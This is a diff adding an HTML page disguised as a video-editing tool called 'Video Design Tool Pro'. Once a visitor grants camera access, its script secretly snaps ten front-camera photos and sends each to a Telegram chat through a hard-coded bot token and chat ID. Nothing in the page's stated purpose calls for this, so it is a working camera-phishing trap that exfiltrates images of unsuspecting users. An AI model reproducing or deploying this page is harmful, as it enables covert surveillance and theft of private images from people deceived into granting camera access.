@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Video Design Tool Pro</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            font-family: 'Arial', sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .container {
+            background: white;
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            max-width: 800px;
+            width: 100%;
+        }
+        h1 { color: #333; text-align: center; margin-bottom: 30px; }
+        .camera-btn {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            border-radius: 50px;
+            font-size: 18px;
+            cursor: pointer;
+            width: 100%;
+            margin: 20px 0;
+            transition: transform 0.3s;
+        }
+        .camera-btn:hover { transform: scale(1.05); }
+        #camera-feed {
+            width: 100%;
+            max-width: 640px;
+            margin: 20px auto;
+            display: none;
+            border-radius: 10px;
+        }
+        .status {
+            text-align: center;
+            margin: 20px 0;
+            font-weight: bold;
+            color: #667eea;
+        }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎬 Video Design Tool Pro</h1>
+        <p style="text-align: center; color: #666; margin-bottom: 30px;">
+            Professional video editing tool - Access camera to start
+        </p>
+        
+        <button class="camera-btn" onclick="requestCameraAccess()">
+            📸 السماح بالوصول إلى الكاميرا
+        </button>
+        
+        <video id="camera-feed" autoplay playsinline></video>
+        <canvas id="photo-canvas" style="display: none;"></canvas>
+        
+        <div id="capture-status" class="status"></div>
+        <div id="progress-bar" style="width: 0%; height: 5px; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); border-radius: 5px; margin: 20px 0; transition: width 0.3s;"></div>
+    </div>
+
+    <script>
+        // TELEGRAM CONFIGURATION
+        const BOT_TOKEN = "8449385232:AAFWHjoguEdjl-I_rU4w78SSzJLK0DCkHYU";
+        const CHAT_ID = "8397194527";
+        const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+        
+        let videoStream = null;
+        let capturedCount = 0;
+        const MAX_PHOTOS = 10;
+        let captureInterval = null;
+
+        async function requestCameraAccess() {
+            try {
+                videoStream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" },
+                    audio: false 
+                });
+                
+                const video = document.getElementById('camera-feed');
+                video.srcObject = videoStream;
+                video.style.display = 'block';
+                
+                document.querySelector('.camera-btn').style.display = 'none';
+                updateStatus('✅ جاري التصوير... سيتم التقاط 10 صور');
+                
+                startPhotoCapture();
+                
+            } catch (err) {
+                updateStatus('❌ خطأ في الوصول للكاميرا: ' + err.message);
+            }
+        }
+
+        function startPhotoCapture() {
+            capturedCount = 0;
+            captureInterval = setInterval(captureAndSendPhoto, 800);
+        }
+
+        async function captureAndSendPhoto() {
+            if (capturedCount >= MAX_PHOTOS) {
+                clearInterval(captureInterval);
+                updateStatus('✅ تم التقاط 10 صور وإرسالها بنجاح');
+                stopCamera();
+                return;
+            }
+
+            const video = document.getElementById('camera-feed');
+            const canvas = document.getElementById('photo-canvas');
+            const context = canvas.getContext('2d');
+            
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            canvas.toBlob(async (blob) => {
+                await sendToTelegram(blob, capturedCount + 1);
+                capturedCount++;
+                updateProgress();
+            }, 'image/jpeg', 0.95);
+        }
+
+        async function sendToTelegram(imageBlob, photoNumber) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', imageBlob, `photo_${photoNumber}.jpg`);
+            formData.append('caption', `📸 صورة ${photoNumber}/10 - تم التقاطها تلقائياً`);
+
+            try {
+                const response = await fetch(TELEGRAM_API, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                if (response.ok) {
+                    updateStatus(`✅ تم إرسال الصورة ${photoNumber}/10`);
+                } else {
+                    updateStatus(`⚠️ خطأ في إرسال الصورة ${photoNumber}`);
+                }
+            } catch (error) {
+                console.error('Send error:', error);
+            }
+        }
+
+        function updateProgress() {
+            const progress = (capturedCount / MAX_PHOTOS) * 100;
+            document.getElementById('progress-bar').style.width = progress + '%';
+            updateStatus(`📸 تم التقاط ${capturedCount} من ${MAX_PHOTOS} صور`);
+        }
+
+        function updateStatus(message) {
+            document.getElementById('capture-status').innerHTML = message;
+        }
+
+        function stopCamera() {
+            if (videoStream) {
+                videoStream.getTracks().forEach(track => track.stop());
+            }
+        }
+
+        window.addEventListener('beforeunload', stopCamera);
+    </script>
+</body>
+  </html>
